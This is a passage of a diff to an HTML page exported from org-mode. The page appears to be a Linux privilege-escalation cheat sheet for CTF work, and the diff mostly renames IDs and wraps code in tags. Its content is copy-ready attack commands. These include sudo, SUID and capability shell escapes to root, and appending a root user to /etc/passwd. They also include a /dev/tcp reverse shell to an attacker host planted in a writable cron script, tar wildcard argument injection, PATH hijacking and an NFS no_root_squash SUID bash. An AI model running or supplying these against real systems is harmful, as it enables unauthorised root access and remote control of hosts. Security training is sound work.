-<pre class="src src-shell">ss -tlnp                          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">listening ports
+<pre class="src src-shell"><code>ss -tlnp                          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">listening ports
 </span>netstat -tlnp 2&gt;/dev/null
 cat /etc/hosts
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga13c176" class="outline-3">
-<h3 id="orga13c176">NFS</h3>
-<div class="outline-text-3" id="text-orga13c176">
+<div id="outline-container-orgffe7589" class="outline-3">
+<h3 id="orgffe7589">NFS</h3>
+<div class="outline-text-3" id="text-orgffe7589">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2c6dc3cb83b54ed9b10ae705e8439eb0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_83881025ec67464b926a8383b8bb9723>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2c6dc3cb83b54ed9b10ae705e8439eb0=document.querySelector('button[name=btn_2c6dc3cb83b54ed9b10ae705e8439eb0]');
-copyBtnbtn_2c6dc3cb83b54ed9b10ae705e8439eb0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`cat /etc/exports\n# no_root_squash on a share → mount it from attacker, create SUID binary\nshowmount -e $IP                  # from attacker\n`);copyBtnbtn_2c6dc3cb83b54ed9b10ae705e8439eb0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2c6dc3cb83b54ed9b10ae705e8439eb0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_83881025ec67464b926a8383b8bb9723=document.querySelector('button[name=btn_83881025ec67464b926a8383b8bb9723]');
+copyBtnbtn_83881025ec67464b926a8383b8bb9723.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`cat /etc/exports\n# no_root_squash on a share → mount it from attacker, create SUID binary\nshowmount -e $IP                  # from attacker\n`);copyBtnbtn_83881025ec67464b926a8383b8bb9723.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_83881025ec67464b926a8383b8bb9723.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">cat /etc/exports
+<pre class="src src-shell"><code>cat /etc/exports
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">no_root_squash on a share &#8594; mount it from attacker, create SUID binary
 </span>showmount -e $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">from attacker</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org8eeac92" class="outline-2">
-<h2 id="org8eeac92">3. Exploitation Vectors</h2>
-<div class="outline-text-2" id="text-org8eeac92">
+<div id="outline-container-orgad62474" class="outline-2">
+<h2 id="orgad62474">3. Exploitation Vectors</h2>
+<div class="outline-text-2" id="text-orgad62474">
 </div>
-<div id="outline-container-org5937293" class="outline-3">
-<h3 id="org5937293">Sudo Abuse</h3>
-<div class="outline-text-3" id="text-org5937293">
+<div id="outline-container-orgbfce672" class="outline-3">
+<h3 id="orgbfce672">Sudo Abuse</h3>
+<div class="outline-text-3" id="text-orgbfce672">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e37d0fc43e3341a588142ecea6500b9a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e1a9c833b33e437aae90deb49fb0c4b0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e37d0fc43e3341a588142ecea6500b9a=document.querySelector('button[name=btn_e37d0fc43e3341a588142ecea6500b9a]');
-copyBtnbtn_e37d0fc43e3341a588142ecea6500b9a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sudo -l\n# Common exploitable patterns:\nsudo /usr/bin/vim       → :!bash\nsudo /usr/bin/find      → sudo find / -exec /bin/bash \\;\nsudo /usr/bin/python3   → sudo python3 -c 'import os; os.system(\"/bin/bash\")'\nsudo /usr/bin/less      → !bash (within less)\nsudo /usr/bin/awk       → sudo awk 'BEGIN {system(\"/bin/bash\")}'\n`);copyBtnbtn_e37d0fc43e3341a588142ecea6500b9a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e37d0fc43e3341a588142ecea6500b9a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e1a9c833b33e437aae90deb49fb0c4b0=document.querySelector('button[name=btn_e1a9c833b33e437aae90deb49fb0c4b0]');
+copyBtnbtn_e1a9c833b33e437aae90deb49fb0c4b0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sudo -l\n# Common exploitable patterns:\nsudo /usr/bin/vim       → :!bash\nsudo /usr/bin/find      → sudo find / -exec /bin/bash \\;\nsudo /usr/bin/python3   → sudo python3 -c 'import os; os.system(\"/bin/bash\")'\nsudo /usr/bin/less      → !bash (within less)\nsudo /usr/bin/awk       → sudo awk 'BEGIN {system(\"/bin/bash\")}'\n`);copyBtnbtn_e1a9c833b33e437aae90deb49fb0c4b0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e1a9c833b33e437aae90deb49fb0c4b0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sudo -l
+<pre class="src src-shell"><code>sudo -l
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Common exploitable patterns:
 </span>sudo /usr/bin/vim       &#8594; :!bash
 sudo /usr/bin/find      &#8594; sudo find / -exec /bin/bash <span style="color: var(--clr-string); background-color: var(--bg-string);">\;</span>
 sudo /usr/bin/python3   &#8594; sudo python3 -c <span style="color: var(--clr-string); background-color: var(--bg-string);">'import os; os.system("/bin/bash")'</span>
 sudo /usr/bin/less      &#8594; !bash (within less)
 sudo /usr/bin/awk       &#8594; sudo awk <span style="color: var(--clr-string); background-color: var(--bg-string);">'BEGIN {system("/bin/bash")}'</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1171,108 +1171,108 @@ Check <a href="20260314T005728--gtfobins__cybersecurity_tool.html">GTFOBins</a> 
 </p>
 </div>
 </div>
-<div id="outline-container-org43545b2" class="outline-3">
-<h3 id="org43545b2">SUID Binary Abuse</h3>
-<div class="outline-text-3" id="text-org43545b2">
+<div id="outline-container-org75c5203" class="outline-3">
+<h3 id="org75c5203">SUID Binary Abuse</h3>
+<div class="outline-text-3" id="text-org75c5203">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_79a8da178bba4069b6a3d2e66c132089>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c1559b9f7e054560b36a9bc56031e131>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_79a8da178bba4069b6a3d2e66c132089=document.querySelector('button[name=btn_79a8da178bba4069b6a3d2e66c132089]');
-copyBtnbtn_79a8da178bba4069b6a3d2e66c132089.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Find SUID binaries then check GTFOBins for each\nfind / -perm -4000 -type f 2>/dev/null\n\n# Common quick wins\n/usr/bin/find -exec /bin/sh -p \\; -quit\n/usr/bin/vim -c ':!/bin/sh'\n# python, perl, bash with SUID — check GTFOBins for exact payload\n`);copyBtnbtn_79a8da178bba4069b6a3d2e66c132089.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_79a8da178bba4069b6a3d2e66c132089.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c1559b9f7e054560b36a9bc56031e131=document.querySelector('button[name=btn_c1559b9f7e054560b36a9bc56031e131]');
+copyBtnbtn_c1559b9f7e054560b36a9bc56031e131.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Find SUID binaries then check GTFOBins for each\nfind / -perm -4000 -type f 2>/dev/null\n\n# Common quick wins\n/usr/bin/find -exec /bin/sh -p \\; -quit\n/usr/bin/vim -c ':!/bin/sh'\n# python, perl, bash with SUID — check GTFOBins for exact payload\n`);copyBtnbtn_c1559b9f7e054560b36a9bc56031e131.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c1559b9f7e054560b36a9bc56031e131.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Find SUID binaries then check GTFOBins for each
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Find SUID binaries then check GTFOBins for each
 </span>find / -perm -4000 -type f 2&gt;/dev/null
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Common quick wins
 </span>/usr/bin/find -exec /bin/sh -p <span style="color: var(--clr-string); background-color: var(--bg-string);">\;</span> -quit
 /usr/bin/vim -c <span style="color: var(--clr-string); background-color: var(--bg-string);">':!/bin/sh'</span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">python, perl, bash with SUID &#8212; check GTFOBins for exact payload</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge64de45" class="outline-3">
-<h3 id="orge64de45">Capabilities Abuse</h3>
-<div class="outline-text-3" id="text-orge64de45">
+<div id="outline-container-orgadd62da" class="outline-3">
+<h3 id="orgadd62da">Capabilities Abuse</h3>
+<div class="outline-text-3" id="text-orgadd62da">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_313f0a65bd5d4ea0b62dd91a7fa8b1b1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_53e84ecd50b249b080adb4e9f400a789>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_313f0a65bd5d4ea0b62dd91a7fa8b1b1=document.querySelector('button[name=btn_313f0a65bd5d4ea0b62dd91a7fa8b1b1]');
-copyBtnbtn_313f0a65bd5d4ea0b62dd91a7fa8b1b1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# python3 with cap_setuid\npython3 -c \"import os; os.setuid(0); os.system('/bin/bash')\"\n\n# perl with cap_setuid\nperl -e 'use POSIX qw(setuid); setuid(0); exec \"/bin/bash\"'\n`);copyBtnbtn_313f0a65bd5d4ea0b62dd91a7fa8b1b1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_313f0a65bd5d4ea0b62dd91a7fa8b1b1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_53e84ecd50b249b080adb4e9f400a789=document.querySelector('button[name=btn_53e84ecd50b249b080adb4e9f400a789]');
+copyBtnbtn_53e84ecd50b249b080adb4e9f400a789.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# python3 with cap_setuid\npython3 -c \"import os; os.setuid(0); os.system('/bin/bash')\"\n\n# perl with cap_setuid\nperl -e 'use POSIX qw(setuid); setuid(0); exec \"/bin/bash\"'\n`);copyBtnbtn_53e84ecd50b249b080adb4e9f400a789.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_53e84ecd50b249b080adb4e9f400a789.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">python3 with cap_setuid
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">python3 with cap_setuid
 </span>python3 -c <span style="color: var(--clr-string); background-color: var(--bg-string);">"import os; os.setuid(0); os.system('/bin/bash')"</span>
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">perl with cap_setuid
 </span>perl -e <span style="color: var(--clr-string); background-color: var(--bg-string);">'use POSIX qw(setuid); setuid(0); exec "/bin/bash"'</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org6a642d4" class="outline-3">
-<h3 id="org6a642d4">Writable /etc/passwd</h3>
-<div class="outline-text-3" id="text-org6a642d4">
+<div id="outline-container-orgbb054d8" class="outline-3">
+<h3 id="orgbb054d8">Writable /etc/passwd</h3>
+<div class="outline-text-3" id="text-orgbb054d8">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2bd7463bde0041868e3ba9d447808ad1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cae2e9a40b4b4ab7a3527e2a4b5f5831>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2bd7463bde0041868e3ba9d447808ad1=document.querySelector('button[name=btn_2bd7463bde0041868e3ba9d447808ad1]');
-copyBtnbtn_2bd7463bde0041868e3ba9d447808ad1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Generate password hash\nopenssl passwd -1 -salt xyz hacked\n\n# Append new root user\necho 'hacker:$1$xyz$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd\nsu hacker\n`);copyBtnbtn_2bd7463bde0041868e3ba9d447808ad1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2bd7463bde0041868e3ba9d447808ad1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cae2e9a40b4b4ab7a3527e2a4b5f5831=document.querySelector('button[name=btn_cae2e9a40b4b4ab7a3527e2a4b5f5831]');
+copyBtnbtn_cae2e9a40b4b4ab7a3527e2a4b5f5831.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Generate password hash\nopenssl passwd -1 -salt xyz hacked\n\n# Append new root user\necho 'hacker:$1$xyz$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd\nsu hacker\n`);copyBtnbtn_cae2e9a40b4b4ab7a3527e2a4b5f5831.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cae2e9a40b4b4ab7a3527e2a4b5f5831.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate password hash
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate password hash
 </span>openssl passwd -1 -salt xyz hacked
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Append new root user
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'hacker:$1$xyz$&lt;hash&gt;:0:0:root:/root:/bin/bash'</span> &gt;&gt; /etc/passwd
 su hacker
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org22495c3" class="outline-3">
-<h3 id="org22495c3">Cron Job Abuse</h3>
-<div class="outline-text-3" id="text-org22495c3">
+<div id="outline-container-orgefa471f" class="outline-3">
+<h3 id="orgefa471f">Cron Job Abuse</h3>
+<div class="outline-text-3" id="text-orgefa471f">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1a665a72b1944028a78628f0a24eef4c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8289f0357f1f4f5cabcc5764f9be72ab>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1a665a72b1944028a78628f0a24eef4c=document.querySelector('button[name=btn_1a665a72b1944028a78628f0a24eef4c]');
-copyBtnbtn_1a665a72b1944028a78628f0a24eef4c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# If a cron script is world-writable\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> /path/to/cron_script.sh\n\n# If cron uses a wildcard (tar, chown, chmod)\n# Create files named to inject arguments\ntouch -- '--checkpoint=1'\ntouch -- '--checkpoint-action=exec=bash shell.sh'\n`);copyBtnbtn_1a665a72b1944028a78628f0a24eef4c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1a665a72b1944028a78628f0a24eef4c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8289f0357f1f4f5cabcc5764f9be72ab=document.querySelector('button[name=btn_8289f0357f1f4f5cabcc5764f9be72ab]');
+copyBtnbtn_8289f0357f1f4f5cabcc5764f9be72ab.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# If a cron script is world-writable\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> /path/to/cron_script.sh\n\n# If cron uses a wildcard (tar, chown, chmod)\n# Create files named to inject arguments\ntouch -- '--checkpoint=1'\ntouch -- '--checkpoint-action=exec=bash shell.sh'\n`);copyBtnbtn_8289f0357f1f4f5cabcc5764f9be72ab.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8289f0357f1f4f5cabcc5764f9be72ab.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If a cron script is world-writable
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If a cron script is world-writable
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -i &gt;&amp; /dev/tcp/$ATTACKER/4444 0&gt;&amp;1'</span> &gt;&gt; /path/to/cron_script.sh
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If cron uses a wildcard (tar, chown, chmod)
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Create files named to inject arguments
 </span>touch -- <span style="color: var(--clr-string); background-color: var(--bg-string);">'--checkpoint=1'</span>
 touch -- <span style="color: var(--clr-string); background-color: var(--bg-string);">'--checkpoint-action=exec=bash shell.sh'</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org004accb" class="outline-3">
-<h3 id="org004accb">Path Hijacking</h3>
-<div class="outline-text-3" id="text-org004accb">
+<div id="outline-container-orgc701792" class="outline-3">
+<h3 id="orgc701792">Path Hijacking</h3>
+<div class="outline-text-3" id="text-orgc701792">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ed479a8bca8c4ed2baf7769c27b53e07>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_31007f3e3d0d4437b55013775582b0cf>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ed479a8bca8c4ed2baf7769c27b53e07=document.querySelector('button[name=btn_ed479a8bca8c4ed2baf7769c27b53e07]');
-copyBtnbtn_ed479a8bca8c4ed2baf7769c27b53e07.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# If a SUID binary calls a command without full path\nstrings /usr/local/bin/suid_binary | grep -v '/'   # find relative calls\n\n# Create malicious binary earlier in PATH\nexport PATH=/tmp:$PATH\necho '/bin/bash -p' > /tmp/targetcommand\nchmod +x /tmp/targetcommand\n/usr/local/bin/suid_binary\n`);copyBtnbtn_ed479a8bca8c4ed2baf7769c27b53e07.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ed479a8bca8c4ed2baf7769c27b53e07.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_31007f3e3d0d4437b55013775582b0cf=document.querySelector('button[name=btn_31007f3e3d0d4437b55013775582b0cf]');
+copyBtnbtn_31007f3e3d0d4437b55013775582b0cf.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# If a SUID binary calls a command without full path\nstrings /usr/local/bin/suid_binary | grep -v '/'   # find relative calls\n\n# Create malicious binary earlier in PATH\nexport PATH=/tmp:$PATH\necho '/bin/bash -p' > /tmp/targetcommand\nchmod +x /tmp/targetcommand\n/usr/local/bin/suid_binary\n`);copyBtnbtn_31007f3e3d0d4437b55013775582b0cf.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_31007f3e3d0d4437b55013775582b0cf.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If a SUID binary calls a command without full path
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If a SUID binary calls a command without full path
 </span>strings /usr/local/bin/suid_binary | grep -v <span style="color: var(--clr-string); background-color: var(--bg-string);">'/'</span>   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">find relative calls
 </span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Create malicious binary earlier in PATH
@@ -1280,46 +1280,46 @@ let res = copyTextToClipboard(`# If a SUID binary calls a command without full p
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'/bin/bash -p'</span> &gt; /tmp/targetcommand
 chmod +x /tmp/targetcommand
 /usr/local/bin/suid_binary
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgc223bc2" class="outline-3">
-<h3 id="orgc223bc2">Kernel Exploits</h3>
-<div class="outline-text-3" id="text-orgc223bc2">
+<div id="outline-container-org5afb251" class="outline-3">
+<h3 id="org5afb251">Kernel Exploits</h3>
+<div class="outline-text-3" id="text-org5afb251">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_792c46be947b4f238f3499f0637a63d9>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_61b8e0bcf0d740eda0934295e8ee3f7d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_792c46be947b4f238f3499f0637a63d9=document.querySelector('button[name=btn_792c46be947b4f238f3499f0637a63d9]');
-copyBtnbtn_792c46be947b4f238f3499f0637a63d9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`uname -r\n# Cross-reference against exploit-db or use:\n./linux-exploit-suggester.sh\n./linux-exploit-suggester-2.pl\n\n# Common: DirtyCow (CVE-2016-5195), overlayfs (CVE-2015-1328)\n# Kernel exploits are last resort — noisy and may crash the system\n`);copyBtnbtn_792c46be947b4f238f3499f0637a63d9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_792c46be947b4f238f3499f0637a63d9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_61b8e0bcf0d740eda0934295e8ee3f7d=document.querySelector('button[name=btn_61b8e0bcf0d740eda0934295e8ee3f7d]');
+copyBtnbtn_61b8e0bcf0d740eda0934295e8ee3f7d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`uname -r\n# Cross-reference against exploit-db or use:\n./linux-exploit-suggester.sh\n./linux-exploit-suggester-2.pl\n\n# Common: DirtyCow (CVE-2016-5195), overlayfs (CVE-2015-1328)\n# Kernel exploits are last resort — noisy and may crash the system\n`);copyBtnbtn_61b8e0bcf0d740eda0934295e8ee3f7d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_61b8e0bcf0d740eda0934295e8ee3f7d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">uname -r
+<pre class="src src-shell"><code>uname -r
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Cross-reference against exploit-db or use:
 </span>./linux-exploit-suggester.sh
 ./linux-exploit-suggester-2.pl
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Common: DirtyCow (CVE-2016-5195), overlayfs (CVE-2015-1328)
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Kernel exploits are last resort &#8212; noisy and may crash the system</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf4c0e15" class="outline-3">
-<h3 id="orgf4c0e15">NFS no<sub>root</sub><sub>squash</sub></h3>
-<div class="outline-text-3" id="text-orgf4c0e15">
+<div id="outline-container-orgc720a17" class="outline-3">
+<h3 id="orgc720a17">NFS no<sub>root</sub><sub>squash</sub></h3>
+<div class="outline-text-3" id="text-orgc720a17">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e7dd3e42fe5c487390511f72bac48481>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0e4e91d088fb4de8bd99ccd281ac3540>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e7dd3e42fe5c487390511f72bac48481=document.querySelector('button[name=btn_e7dd3e42fe5c487390511f72bac48481]');
-copyBtnbtn_e7dd3e42fe5c487390511f72bac48481.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# On attacker — mount the share\nmkdir /tmp/nfs\nmount -t nfs $TARGET:/share /tmp/nfs\n\n# Create SUID bash\ncp /bin/bash /tmp/nfs/bash\nchmod +s /tmp/nfs/bash\n\n# On target — execute\n/share/bash -p\n`);copyBtnbtn_e7dd3e42fe5c487390511f72bac48481.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e7dd3e42fe5c487390511f72bac48481.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0e4e91d088fb4de8bd99ccd281ac3540=document.querySelector('button[name=btn_0e4e91d088fb4de8bd99ccd281ac3540]');
+copyBtnbtn_0e4e91d088fb4de8bd99ccd281ac3540.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# On attacker — mount the share\nmkdir /tmp/nfs\nmount -t nfs $TARGET:/share /tmp/nfs\n\n# Create SUID bash\ncp /bin/bash /tmp/nfs/bash\nchmod +s /tmp/nfs/bash\n\n# On target — execute\n/share/bash -p\n`);copyBtnbtn_0e4e91d088fb4de8bd99ccd281ac3540.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0e4e91d088fb4de8bd99ccd281ac3540.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">On attacker &#8212; mount the share
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">On attacker &#8212; mount the share
 </span>mkdir /tmp/nfs
 mount -t nfs $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">TARGET</span>:/share /tmp/nfs
 
@@ -1329,14 +1329,14 @@ chmod +s /tmp/nfs/bash
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">On target &#8212; execute
 </span>/share/bash -p
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org24ad65f" class="outline-2">
-<h2 id="org24ad65f">4. Quick Wins to Check First</h2>
-<div class="outline-text-2" id="text-org24ad65f">
+<div id="outline-container-org5dc2ea7" class="outline-2">
+<h2 id="org5dc2ea7">4. Quick Wins to Check First</h2>
+<div class="outline-text-2" id="text-org5dc2ea7">
 <p>
 In order — these resolve the fastest in CTF contexts:
 </p>
@@ -1355,9 +1355,9 @@ In order — these resolve the fastest in CTF contexts:
 </ol>
 </div>
 </div>
-<div id="outline-container-orgb82dc67" class="outline-2">
